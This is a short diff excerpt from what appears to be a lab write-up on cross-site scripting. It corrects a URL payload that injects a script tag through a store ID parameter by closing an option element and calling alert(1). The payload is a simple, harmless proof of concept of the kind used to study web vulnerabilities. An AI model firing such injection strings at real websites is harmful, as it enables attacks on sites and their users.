@@ -138,7 +138,7 @@ viewed.***
         ```
     3. Craft the XSS payload.
         ```html
-        /product?productId=1&storeId=<option><script>alert(1)</script>
+        /product?productId=1&storeId=</option><script>alert(1)</script>
         ```
 
 > NOTE:<br>
